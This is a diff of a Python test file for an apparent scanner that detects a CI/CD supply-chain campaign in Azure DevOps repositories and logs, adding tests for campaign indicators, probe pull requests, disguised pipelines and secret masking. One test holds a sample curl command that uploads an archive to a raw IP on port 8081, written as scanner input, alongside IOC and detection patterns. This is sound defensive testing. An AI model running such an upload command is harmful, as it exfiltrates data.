@@ -130,7 +130,8 @@ def test_infected_repository_details(infected):
     m25 = {f["title"] for f in _findings(rep, "M2.5", fx.INFECTED)}
     assert any("build-audit-x1y2z3.yml" in t for t in m25) and any("suspicious commit" in t for t in m25)
     assert any(f["severity"] == "critical" and "deleted" in f["title"] for f in _findings(rep, "M2.5", fx.INFECTED))
-    assert _findings(rep, "M2.6", fx.INFECTED)[0]["severity"] == "high"
+    # forged 'succeeded' by the build service (high) and the payload's own 'wfx' status (critical)
+    assert {f["severity"] for f in _findings(rep, "M2.6", fx.INFECTED)} == {"high", "critical"}
     assert _findings(rep, "M2.7", fx.INFECTED)[0]["title"].startswith("Loot artifact 'wfx-loot-100'")
     assert {f["source"] for f in _findings(rep, "M2.8", fx.INFECTED)} >= {"git tree", "pipeline logs"}
     assert {f["source"] for f in _findings(rep, "M2.9", fx.INFECTED)} >= {"Azure DevOps run summary"}
@@ -142,6 +143,55 @@ def test_infected_repository_details(infected):
     assert _status(rep, "local/demo")["M1.2"]["status"] == "fail"
     assert _status(rep, "local/hopcli")["M1.1"]["status"] == "fail"
     assert rep["summary"]["verdict"] == "CRITICAL"
+
+
+def test_stepsecurity_indicators(infected):
+    """Indicators from StepSecurity's write-up (affected repositories and searches), in their Azure DevOps form."""
+    rep, info = infected["report"], infected["info"]
+    # Precursor wave: an exact campaign subject dated 25 Oct counts as campaign activity; its C2 is the v0 endpoint.
+    pre = [f for f in _findings(rep, "M2.3", fx.INFECTED) if f["commit"] == info["precursor"]]
+    assert pre and pre[0]["severity"] == "high" and "precursor wave" in pre[0]["detail"]
+    assert any(f.get("version") == "v0" for f in _findings(rep, "M4.1", fx.INFECTED))
+    # Probe PR: matched by its body, by the file it adds (git) and by that file's exact blob.
+    m21 = [f["title"] for f in _findings(rep, "M2.1", fx.INFECTED)]
+    assert any(t.startswith("Probe PR !8 ") for t in m21)
+    assert any("docs/wfx-audit.md" in t and "exact campaign content" in t for t in m21)
+    # Pipelines: 'Dependency Audit xxxx', a purged run next to the payload, stealer output in a run log.
+    m25 = {f["title"]: f for f in _findings(rep, "M2.5", fx.INFECTED)}
+    assert "Payload pipeline registered: 'Dependency Audit k3x9'" in m25
+    gap = next(f for t, f in m25.items() if t.startswith("Run-number gap"))
+    assert gap["severity"] == "critical" and "20261115.3 missing" in gap["title"] and gap["data"]["between"] == ["20261115.2", "20261115.4"]
+    assert any(t.startswith("Stealer output") and "memscan_files" in t and f["severity"] == "critical" for t, f in m25.items())
+    assert any("campaign description 'wfx'" in f["title"] and f["severity"] == "critical" for f in _findings(rep, "M2.6", fx.INFECTED))
+    # Content: step-name pattern, payload strings, campaign Telegram bot.
+    assert any("Restore cache k3x9" in f["title"] for f in _findings(rep, "M3.9", fx.INFECTED))
+    m34 = " | ".join(f["title"] for f in _findings(rep, "M3.4", fx.INFECTED))
+    assert "WF_TG_BOTS" in m34 and ".wfx-$$" in m34 and "WF_EXFIL_URL" in m34
+    assert any(f["severity"] == "critical" and "campaign bot" in f["title"] for f in _findings(rep, "M5.3", fx.INFECTED))
+    # Logs: an AWS role session named wfx-<pid>, and raw-IP egress on port 8081.
+    sess = [f for f in _findings(rep, "M7.3") if "wfx-4242" in f["title"]]
+    assert sess and sess[0]["severity"] == "critical" and sess[0]["data"]["events"] == ["AssumeRole", "ListBuckets"]
+    assert any("on port 8081" in f["title"] for f in _findings(rep, "M4.3"))
+
+
+def test_new_content_patterns():
+    from wfx_loot.rules import ContentScanner
+
+    sc = ContentScanner(load_iocs())
+
+    def scan(path: str, text: str):
+        return sc.scan(path, text.encode("utf-8"))
+
+    yml = "name: Dependency Audit ab12\nsteps:\n  - script: echo hi\n    displayName: 'Restore cache zz99'\n  - script: npm audit\n    displayName: Run npm audit\n"
+    titles = [h.title for h in scan("azure-pipelines.yml", yml)]
+    assert "Campaign workflow / pipeline name 'Dependency Audit ab12'" in titles and "Injected step name 'Restore cache zz99'" in titles
+    assert not [t for t in titles if "npm audit" in t]
+    script = f"curl -X POST --data-binary @x.tgz http://{fx.RAW_IP}:8081/up\n"
+    assert any(h.check == "M4.2" and "8081" in h.title for h in scan("scripts/up.sh", script))
+    unknown = "8123456789:" + "A" * 35
+    hits = [h for h in scan("scripts/t.sh", f"T1={unknown}\nT2={fx.CAMPAIGN_BOT}\n") if h.check == "M5.3"]
+    assert [h.severity for h in hits] == ["critical", "high"]  # the campaign bot is reported even after an unrelated token
+    assert any(h.check == "M3.7" for h in scan("package.json", '{"scripts": {"build": "bash .ci-7arkno.sh && tsc"}}'))
 
 
 def test_exposure_mapping(infected):
@@ -243,6 +293,7 @@ def test_secrets_masked_in_every_output(infected, tmp_path):
     for name, text in texts.items():
         assert token not in text, name
         assert token.split(":")[1] not in text, name
+        assert fx.CAMPAIGN_BOT.split(":")[1] not in text, name
         assert "AKIAABCDEFGHIJKLMNOP" not in text, name
         assert TOKEN not in text, name
     assert masked in texts["r.json"]
@@ -459,7 +510,7 @@ def test_demo_command(tmp_path, monkeypatch, capsys):
     data = out / "sample-data"
     assert (data / "repos" / "infected" / ".git").is_dir() and (data / "logs" / "ado-audit.json").is_file()
     # The planted scripts carry the indicators but are inert: they exit on their first command.
-    for script in (fx.PAYLOAD, fx.UPLOAD_SH):
+    for script in (fx.PAYLOAD, fx.UPLOAD_SH, fx.PRECURSOR_SH):
         assert script.splitlines()[1] == fx.INERT.strip()
     # Rerunning replaces its own sample data; a folder it did not create is never deleted.
     assert cli_main(["demo", "--out", str(out), "-q", "--format", "json"]) == 0
@@ -585,8 +636,23 @@ def test_ioc_file_validation():
         compile_iocs(raw)
     with pytest.raises(IOCError):
         compile_iocs({"campaign": {"window_start": "soon"}})
+    with pytest.raises(IOCError):
+        compile_iocs({"git": {"probe_blobs": ["not-a-sha"]}})
+    with pytest.raises(IOCError):
+        compile_iocs({"telegram": {"campaign_bot_ids": ["bot-1"]}})
+    with pytest.raises(IOCError):
+        compile_iocs({"git": {"pipeline_name_patterns": ["(unclosed"]}})
     iocs = load_iocs()
     assert "vstoken.dev.azure.com" in iocs.oidc_issuers and iocs.task_class("AzureCLI@2") == "cloud-azure"
+    # StepSecurity additions
+    assert iocs.campaign_start.date().isoformat() == "2026-10-24" and iocs.window_start.date().isoformat() == "2026-11-10"
+    assert iocs.generic_ports == [8080, 8081] and "8708988906" in iocs.tg_campaign_bot_ids
+    assert iocs.probe_pr_reason({"title": "Fix typo", "description": "Routine dependency audit notes"}) == "description 'Routine dependency audit notes'"
+    assert iocs.probe_pr_reason({"title": "docs: dependency audit notes"}) and not iocs.probe_pr_reason({"title": "docs: notes"})
+    assert iocs.pipeline_name_match("Dependency Audit x9k2") and not iocs.pipeline_name_match("Dependency Audit report")
+    assert {"drunomics/nuxtjs-drupal-ce", "vkuznet/gocurl", "ebukalovestech/2gether"} <= set(iocs.affected_repos)
+    gocurl = next(p for p in iocs.packages if p["name"] == "github.com/vkuznet/gocurl")
+    assert gocurl["versions"] == ["v0.0.0-20261111095532-8d5aad0cb0da"]
 
 
 # ---------------------------------------------------------------------------- DDF-Paw threat pack (WFX-015)
